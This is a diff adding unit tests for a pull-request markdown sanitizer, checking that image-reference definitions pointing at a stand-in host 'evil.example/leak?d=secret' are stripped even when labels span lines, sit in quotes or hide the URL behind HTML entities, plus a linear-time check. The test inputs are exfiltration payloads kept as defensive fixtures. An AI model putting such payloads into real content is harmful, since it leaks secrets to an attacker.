@@ -121,6 +121,23 @@ describe("sanitizePrMarkdown", () => {
 			expect(angle).not.toContain("evil.example")
 		})
 
+		it("strips definitions whose label spans lines", () => {
+			for (const md of [
+				"![a\nb]\n\n[a\nb]: <https&#58;//evil.example/leak?d=secret>",
+				"![a b c]\n\n> [a\n> b\n> c]: https&#58;//evil.example/leak",
+			]) {
+				expect(sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })).not.toContain("evil.example")
+			}
+			const ok = sanitizePrMarkdown("[a\nb]: https://maple.dev/x\n\n[go][a b]", {
+				repositoryUrl: REPO_URL,
+			})
+			expect(ok).toContain("https://maple.dev/x")
+			// An open bracket that never reaches `]:` is prose and stays.
+			expect(sanitizePrMarkdown("[see\nthis] and more", { repositoryUrl: REPO_URL })).toBe(
+				"[see\nthis] and more",
+			)
+		})
+
 		it("strips definitions indented four or more spaces inside list items", () => {
 			// GitHub renders each as a live image (checked with its markdown API); the entity dodges the bare-URL pass.
 			for (const md of [
@@ -693,6 +710,12 @@ describe("sanitizer review follow-ups", () => {
 			`[ok](https://evil.example/${Str.repeat(depth)("(")}${Str.repeat(depth)(")")})`
 		expect(sanitizePrMarkdown(nested(32))).toBe("ok")
 		expect(sanitizePrMarkdown(nested(33))).not.toContain("evil.example")
+	})
+
+	it("stays linear on many lines that open a label and never close it", () => {
+		const start = performance.now()
+		sanitizePrMarkdown(Str.repeat(20_000)("[x\n"))
+		expect(performance.now() - start).toBeLessThan(500)
 	})
 
 	it("checks nested quote markers for HTML blocks in linear time", () => {
